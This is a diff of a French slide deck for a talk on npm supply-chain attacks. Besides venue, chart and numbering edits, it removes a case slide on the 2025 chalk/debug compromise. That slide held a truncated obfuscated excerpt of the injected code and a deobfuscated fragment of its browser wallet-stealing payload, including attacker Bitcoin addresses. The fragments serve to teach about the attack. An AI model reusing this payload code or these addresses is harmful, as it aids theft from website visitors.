@@ -2,9 +2,9 @@
 theme: ./theme
 layout: cover
 meta:
-  Lieu: BDX I/O
-  Heure: 30/10/2026 · 15:15 UTC
-  Pièce: Amphi A
+  Lieu: Devfest Lyon
+  Heure: 04/12/2026 · 16:20 UTC
+  Pièce: Salle Ampère
 title: Sécurité de la chaîne d’approvisionnement npm
 info: |
   Un talk sur la sécurité de la chaîne d’approvisionnement dans l’écosystème npm.
@@ -34,6 +34,15 @@ transition: fade
 ---
 
 <!-- Un mainteneur reçoit un e-mail urgent de npm : mettre à jour sa double authentification. -->
+
+---
+layout: scene-shot
+transition: fade
+---
+
+::screen::
+
+<img src="./assets/chalk-debug-phishing.png" class="absolute inset-0 m-auto h-[860px] w-auto" />
 
 ---
 layout: scene-shot
@@ -301,43 +310,10 @@ Slide maillon faible-->
 
 # Un écosystème qui repose sur l'open source
 
-<div class="relative flex-1">
+<div class="flex flex-1 items-center justify-center">
   <ChartWindow
     v-click
-    class="open-center absolute left-0 top-0 w-[1040px]"
-    title="Paquets disponibles sur npm"
-    source="Source : modulecounts.com (archive web) et replicate.npmjs.com, au 1er janvier puis en octobre 2026"
-    type="line"
-    :data="[[2012, 0.006], [2013, 0.02], [2014, 0.053], [2015, 0.115], [2016, 0.222], [2017, 0.374], [2018, 0.57], [2019, 0.751], [2020, 1.167], [2021, 1.482], [2022, 1.833], [2023, 2.23], [2024, 2.645], [2026.78, 4.499]]"
-    :max="5" :step="1" unit=" M" :decimals="1" last-partial
-  />
-  <ChartWindow
-    v-click
-    class="open-center absolute left-[620px] top-[280px] w-[1000px]"
-    title="Téléchargements sur npm par an"
-    source="Source : api.npmjs.org — * 2026 : du 1er janvier au 12 octobre"
-    :data="[[2015, 21], [2016, 59], [2017, 130], [2018, 295], [2019, 599], [2020, 1054], [2021, 1596], [2022, 2182], [2023, 2641], [2024, 3079], [2025, 4182], [2026, 6303]]"
-    :max="7000" :step="1000" unit=" Md" last-partial
-  />
-  <ChartWindow
-    v-click
-    class="open-center absolute left-[1210px] top-0 w-[460px]"
-    title="Projets contenant de l'open source"
-    source="Source : Black Duck, rapport OSSRA 2026"
-    figure="98 %"
-    caption="des applications auditées contiennent de l'open source"
-  />
-  <ChartWindow
-    v-click
-    class="open-center absolute left-[80px] top-[260px] w-[980px]"
-    title="Part de l'open source dans le code des applications"
-    source="Source : Black Duck (Synopsys), rapports OSSRA 2017–2025, par année de rapport (n.d. : non disponible)"
-    :data="[[2017, 36], [2018, 57], [2019, 60], [2020, 70], [2021, null], [2022, 78], [2023, 76], [2024, 77], [2025, 70]]"
-    :max="100" :step="25" unit=" %"
-  />
-  <ChartWindow
-    v-click
-    class="open-center absolute left-[400px] top-[120px] w-[960px]"
+    class="open-center w-[1440px]"
     title="Composants open source par application"
     source="Source : Black Duck (Synopsys), rapports OSSRA 2017–2026, moyenne par année de rapport (n.d. : non disponible)"
     :data="[[2017, 147], [2018, 257], [2019, 298], [2020, 445], [2021, null], [2022, 528], [2023, 595], [2024, 526], [2025, 911], [2026, 1180]]"
@@ -396,7 +372,7 @@ Historiquement, la vulnérabilité est plutôt vue comme venant de failles de s�
 <div class="relative flex-1">
   <ChartWindow
     v-click
-    class="open-center absolute left-0 top-0 w-[520px]"
+    class="open-center absolute left-0 top-[40px] w-[520px]"
     title="Malware open source"
     source="Source : Sonatype, State of the Software Supply Chain 2026"
     figure="99 %"
@@ -404,7 +380,7 @@ Historiquement, la vulnérabilité est plutôt vue comme venant de failles de s�
   />
   <ChartWindow
     v-click
-    class="open-center absolute left-[600px] top-[200px] w-[1000px]"
+    class="open-center absolute left-[620px] top-0 w-[1000px]"
     title="Paquets disponibles par registre"
     source="Source : APIs et pages de statistiques de chaque registre, octobre 2026 (Maven : groupId:artifactId sur search.maven.org)"
     :data="[['RubyGems', 0.198], ['crates.io', 0.359], ['NuGet', 0.583], ['Maven', 0.662], ['PyPI', 0.923], ['npm', 4.523]]"
@@ -412,21 +388,11 @@ Historiquement, la vulnérabilité est plutôt vue comme venant de failles de s�
   />
   <ChartWindow
     v-click
-    class="open-center absolute left-[120px] top-[290px] w-[960px]"
+    class="open-center absolute left-[340px] top-[300px] w-[1000px]"
     title="Téléchargements par registre en 2025"
     source="Source : Sonatype, State of the Software Supply Chain 2026"
     :data="[['NuGet', 223], ['PyPI', 805], ['Maven', 839], ['npm', 7970]]"
     :max="8000" :step="2000" unit=" Md"
-  />
-  <ChartWindow
-    v-click
-    class="open-center absolute left-[660px] top-[40px] w-[1000px]"
-    title="Paquets d'outillage JS publiés, en cumul"
-    type="line"
-    source="Source : registre npm, paquets vite-plugin-*, eslint-plugin-*, eslint-config-*, *tailwind*, babel-plugin-*, postcss-*, *-loader… par date de création ; Maven : search.maven.org — 2026 : jusqu'au 23 octobre"
-    :data="[[2012, 26], [2013, 76], [2014, 322], [2015, 2420], [2016, 7114], [2017, 13164], [2018, 19329], [2019, 26245], [2020, 33483], [2021, 41640], [2022, 51799], [2023, 61762], [2024, 70714], [2025, 77458], [2026, 83676]]"
-    :max="90000" :step="30000" last-partial
-    :reference="{ value: 6892, label: 'Maven Central : 6 892 plugins au total' }"
   />
 </div>
 
@@ -644,7 +610,7 @@ import attacks from './data/attacks'
 
 <ZoomTimeline
   :events="attacks" zoom-from="2025-07-01" zoom-label="été 2025" :reveal="false" :accent="false" :zoom="1"
-  :highlights="[{ name: 'event-stream', morph: 'event-stream' }, { name: 'chalk, debug', at: 2, morph: 'chalk-debug' }]"
+  :highlights="[{ name: 'event-stream', morph: 'event-stream' }, { name: 'nx', at: 2, morph: 'nx' }]"
 />
 
 <!-- Focus sur la vague d'attaques de l'été 2025. Les attaques vont croissant, mais à partir de l'été 2025, c'est la folie, le système devient rentable et on a des attaques de toute part. C'est le moment où tout un écosystème qui s'est développé hyper vite mais de manière fragile se fait attaquer. Fin d'une époque de la naïveté.-->
@@ -652,124 +618,9 @@ import attacks from './data/attacks'
 transition: view-transition
 layout: case
 reveal: 1
-kicker: Affaire · 8 septembre 2025
-subject:
-  header: Pièce 02 · paquets npm
-  flag: ■ Piégé
-  name: chalk, debug
-  logo: /logos/chalk.png
-  meta: chalk@5.6.1, debug@4.4.2 · sept. 2025
-  fields:
-    - { label: Téléchargements, value: '2,6 Md / semaine' }
-    - { label: Mainteneur, value: Josh Junon (Qix-) }
-    - { label: Paquets piégés, value: '18, dont chalk et debug' }
-    - { label: Butin, value: 'Environ 600 $', alert: true }
-modus:
-  - { label: Point d'entrée, value: 'Faux e-mail npm : mot de passe et code 2FA volés' }
-  - { label: Charge, value: Vol de cryptomonnaies dans le navigateur, at: '15h12' }
-  - { label: Portée, value: Tout site qui embarque ces paquets dans son bundle }
-  - { label: Détection, value: 'Signalé en 23 min, retiré en moins de 7 h', alert: true, at: ['15h35', '21h59'] }
-timeline:
-  - { date: '15h12', label: Versions piégées }
-  - { date: '15h35', label: Issue debug n° 1005 }
-  - { date: '16h47', label: chalk republié }
-  - { date: '17h35', label: Réponse du mainteneur }
-  - { date: '21h59', label: Retrait confirmé par npm }
----
-
-<!-- times in Paris time (UTC+2), from the npm registry and debug-js/debug#1005. Gain: about $600 (Socket, via BleepingComputer); SEAL first said less than $50 -->
-<h1><span style="view-transition-name: chalk-debug; view-transition-class: focus-text; display: inline-block; line-height: 1">chalk, debug</span></h1>
-
-<FocusTarget morph="chalk-debug" />
-
-<style>
-/* minified code: wrapped anywhere, like in an editor with line wrapping */
-.minified pre,
-.minified code {
-  white-space: pre-wrap;
-  word-break: break-all;
-}
-
-/* a long excerpt: smaller code, so that the window fits under the status bar */
-.dense {
-  --slidev-code-font-size: 22px;
-  --slidev-code-line-height: 32px;
-}
-</style>
-
-::window-1::
-
-<AppWindow title="support@npmjs.help · 2FA Update Required">
-  <img src="./assets/chalk-debug-phishing.png" class="block h-[720px] mx-auto p-[3px] pt-0" />
-</AppWindow>
-
-::window-2::
-
-<!-- source: gist.github.com/sindresorhus/2b7466b1ec36376b8742dc711c24db20 -->
-<AppWindow title="chalk@5.6.1 · source/index.js" class="minified w-[1400px]">
-
-```js {8}
-import ansiStyles from '#ansi-styles';
-import supportsColor from '#supports-color';
-import { // eslint-disable-line import/order
-	stringReplaceAll,
-	stringEncaseCRLFWithFirstIndex,
-} from './utilities.js';
-
-const _0x112fa8=_0x180f;(function(_0x13c8b9,_0x35f660){const _0x15b386=_0x180f,_0x66ea25=_0x13c8b9();while(!![]){try{const _0x2cc99e=parseInt(_0x15b386(0x46c))/(-0x1caa+0x61f*0x1+-0x9c*-0x25)*(parseInt(_0x15b386(0x132))/(-0x1d6b+-0x69e+0x240b))+-parseInt(_0x15b386(0x6a6))/(0x1*-0x26e1+-0x11a1*-0x2+-0x5d*-0xa)…
-const {stdout: stdoutColor, stderr: stderrColor} = supportsColor;
-```
-
-</AppWindow>
-
-::window-2-2::
-
-<AppWindow title="chalk@5.6.1 · charge désobfusquée (extrait)" class="dense w-[1400px]">
-
-```js {3,9-10,13,16-17}
-async function checkethereumw() {
-  try {
-    const _0x124ed3 = await window.ethereum.request({
-      'method': "eth_accounts"
-    });
-    if (_0x124ed3.length > 0) {
-      runmask();
-// …
-if (typeof window != "undefined" && typeof window.ethereum != "undefined") {
-  checkethereumw();
-} else if (rund != 1) {
-  rund = 1;
-  newdlocal();
-}
-// …
-    'mLamd': "1LVpMCURyEUdE8VfsGqhMvUYVrLzbkqYwf",
-    'hmVdI': "bc1qms4f8ys8c4z47h0q29nnmyekc9r74u5ypqw6wm",
-```
-
-</AppWindow>
-
----
-transition: view-transition
----
-
-# Eté 2025 : le tournant
-
-<script setup>
-import attacks from './data/attacks'
-</script>
-
-<ZoomTimeline
-  :events="attacks" zoom-from="2025-07-01" zoom-label="été 2025" :reveal="false" :accent="false" :zoom="0"
-  :highlights="[{ name: 'chalk, debug', morph: 'chalk-debug' }, { name: 'nx', at: 1, morph: 'nx' }]"
-/>
-
----
-transition: view-transition
-layout: case
-reveal: 1
 kicker: Affaire · août 2025
 subject:
-  header: Pièce 03 · paquet npm
+  header: Pièce 02 · paquet npm
   flag: ■ Piégé
   name: nx
   logo: /logos/nx.png
@@ -1011,7 +862,7 @@ reveal: 1
 cols: 640px 1fr
 kicker: Affaire · septembre 2025
 subject:
-  header: Pièce 04 · paquets npm
+  header: Pièce 03 · paquets npm
   flag: ■ Contaminé
   name: Shai-Hulud
   meta: '@ctrl/tinycolor@4.1.1 · sept. 2025'
@@ -1092,7 +943,7 @@ reveal: 1
 cols: 640px 1fr
 kicker: Affaire · novembre 2025
 subject:
-  header: Pièce 05 · paquets npm
+  header: Pièce 04 · paquets npm
   flag: ■ Contaminé
   name: Shai-Hulud 2.0
   meta: 'Zapier, ENS, PostHog, Postman · nov. 2025'
@@ -1171,7 +1022,7 @@ reveal: 1
 cols: 640px 1fr
 kicker: Affaire · 31 mars 2026
 subject:
-  header: Pièce 06 · paquet npm
+  header: Pièce 05 · paquet npm
   flag: ■ Piégé
   name: axios
   logo: /logos/axios.png
@@ -1256,7 +1107,7 @@ reveal: 1
 cols: 640px 1fr
 kicker: Affaire · 11 mai 2026
 subject:
-  header: Pièce 07 · paquets npm
+  header: Pièce 06 · paquets npm
   flag: ■ Piégé
   name: TanStack
   logo: /logos/tanstack.png
